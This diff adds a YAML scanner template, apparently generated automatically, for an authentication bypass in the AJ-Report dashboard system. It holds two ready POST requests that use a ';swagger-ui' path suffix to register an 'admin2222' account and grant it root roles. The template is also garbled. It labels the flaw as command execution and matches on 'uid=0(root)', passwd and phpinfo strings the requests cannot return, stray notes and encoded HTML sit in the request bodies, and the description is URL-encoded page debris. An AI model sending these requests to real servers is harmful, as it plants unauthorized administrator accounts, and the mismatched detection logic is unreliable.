@@ -1,0 +1,92 @@
+Id:
+VulnIde: 'vuln-Tss-18868'
+Name: 'AJ-Report数据大屏系统accessUser任意用户注册漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/accessUser;swagger-ui'
+    Headers: |-
+      Accept: application/json, text/plain, */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36
+      Content-Type: application/json;charset=UTF-8
+      Referer: http://192.168.169.223:9095/index.html
+    PostData: |-
+      {"id":1,"createBy":"admin2222","createByView":null,"createTime":"2019-07-23 16:00:38","updateBy":"admin","updateByView":null,"updateTime":"2019-07-23 16:00:38","version":1,"loginName":"admin2222","realName":"管理员","phone":"18019216253","email":"admin1@admin.com","enableFlag":1,"deleteFlag":0,"lastLoginIp":"172.30.16.129","lastLoginTime":"2018-08-20 14:04:02","remark":null,"roleCodeList":["root","designer","viewer"],"accessKey":"89179297f058467d3ae656ba9234ae3d"}
+      2.修改用户权限为admin
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/accessUser/saveRoleTree;swagger-ui?showMoreSearch=false&pageNumber=1&pageSize=10'
+    Headers: |-
+      Accept: application/json, text/plain, */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36
+      Content-Type: application/json;charset=UTF-8
+      Referer: http://192.168.169.223:9095/index.html
+    PostData: |-
+      {"loginName":"admin2222","roleCodeList":["root","designer","viewer"]}%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】AJ-Report数据大屏系统accessUser任意用户注册漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch2 data-lake-id="y4ux2" id="y4ux2"%3E%3Cspan data-lake-id="u4c0b7863" id="u4c0b7863"%3E一、漏洞简介%3C/span%3E%3C/h2%3E%3Cp data-lake-id="udc310af1" id="udc310af1"%3E%3Cspan data-lake-id="u27327f33" id="u27327f33" style="color: rgb(0, 0, 0)"%3EAJ-Report是一个完全开源的BI平台，酷炫大屏展示，能随时随地掌控业务动态，让每个决策都有数据支撑。多数据源支持，内置mysql、elasticsearch、kudu等多种驱动，支持自定义数据集省去数据接口开发，支持17+种大屏组件，不会开发，照着设计稿也可以制作大屏。三步轻松完成大屏设计：配置数据源---->写SQL配置数据集---->拖拽配置大屏---->保存发布。%3C/span%3E%3Cspan data-lake-id="uffe02456" id="uffe02456" style="color: rgb(0, 0, 0)"%3EAJ-Report开源数据大屏%3C/span%3E%3Ccode data-lake-id="u56a3c059" id="u56a3c059"%3E%3Cspan data-lake-id="uf54e9be3" id="uf54e9be3"%3E<font style="color:rgb(30, 107, 184);">/dataSetParam/accessUser;swagger-ui/</font>%3C/span%3E%3C/code%3E%3Cspan data-lake-id="ue6a19137" id="ue6a19137" style="color: rgb(0, 0, 0)"%3E接口存在远程命令执行漏洞，未经身份验证的远程攻击者可以利用此类漏洞执行任意命令，写入后门文件，最终可获取服务器权限。%3C/span%3E%3C/p%3E%3Ch2 data-lake-id="QFCxp" id="QFCxp"%3E%3Cspan data-lake-id="ud6c3329f" id="ud6c3329f"%3E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-42007）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142007
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AJ-Report数据大屏系统accessUser任意用户注册漏洞
+    Description: |
+      【语料描述】AJ-Report数据大屏系统accessUser任意用户注册漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch2 data-lake-id="y4ux2" id="y4ux2"%3E%3Cspan data-lake-id="u4c0b7863" id="u4c0b7863"%3E一、漏洞简介%3C/span%3E%3C/h2%3E%3Cp data-lake-id="udc310af1" id="udc310af1"%3E%3Cspan data-lake-id="u27327f33" id="u27327f33" style="color: rgb(0, 0, 0)"%3EAJ-Report是一个完全开源的BI平台，酷炫大屏展示，能随时随地掌控业务动态，让每个决策都有数据支撑。多数据源支持，内置mysql、elasticsearch、kudu等多种驱动，支持自定义数据集省去数据接口开发，支持17+种大屏组件，不会开发，照着设计稿也可以制作大屏。三步轻松完成大屏设计：配置数据源---->写SQL配置数据集---->拖拽配置大屏---->保存发布。%3C/span%3E%3Cspan data-lake-id="uffe02456" id="uffe02456" style="color: rgb(0, 0, 0)"%3EAJ-Report开源数据大屏%3C/span%3E%3Ccode data-lake-id="u56a3c059" id="u56a3c059"%3E%3Cspan data-lake-id="uf54e9be3" id="uf54e9be3"%3E<font style="color:rgb(30, 107, 184);">/dataSetParam/accessUser;swagger-ui/</font>%3C/span%3E%3C/code%3E%3Cspan data-lake-id="ue6a19137" id="ue6a19137" style="color: rgb(0, 0, 0)"%3E接口存在远程命令执行漏洞，未经身份验证的远程攻击者可以利用此类漏洞执行任意命令，写入后门文件，最终可获取服务器权限。%3C/span%3E%3C/p%3E%3Ch2 data-lake-id="QFCxp" id="QFCxp"%3E%3Cspan data-lake-id="ud6c3329f" id="ud6c3329f"%3E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-42007）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-42007)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-42007). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
